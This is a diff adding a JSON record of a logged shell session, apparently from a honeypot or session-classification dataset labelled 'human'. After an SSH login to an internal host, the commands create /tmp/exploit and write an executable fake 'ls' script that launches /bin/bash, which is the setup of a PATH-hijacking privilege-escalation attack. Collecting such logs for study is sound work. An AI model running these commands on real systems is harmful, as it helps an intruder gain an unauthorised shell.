@@ -1,0 +1,74 @@
+{
+ "session_id": "durand-dd38607a-9d00-41ba-b359-6f0784ab8e2f-9-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1760700661.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ssh ot-user@10.0.0.11 -p 2222",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ccc",
+   "t_start": 756.0,
+   "t_enter": 756.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "mkdir /tmp/exploit",
+   "t_start": 760.0,
+   "t_enter": 760.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "cd /tmp/exploit",
+   "t_start": 761.0,
+   "t_enter": 761.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "echo '#!/bin/bash' > ls",
+   "t_start": 761.0,
+   "t_enter": 761.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "echo '/bin/bash' >> ls",
+   "t_start": 761.0,
+   "t_enter": 761.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "chmod +x ls",
+   "t_start": 761.0,
+   "t_enter": 761.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
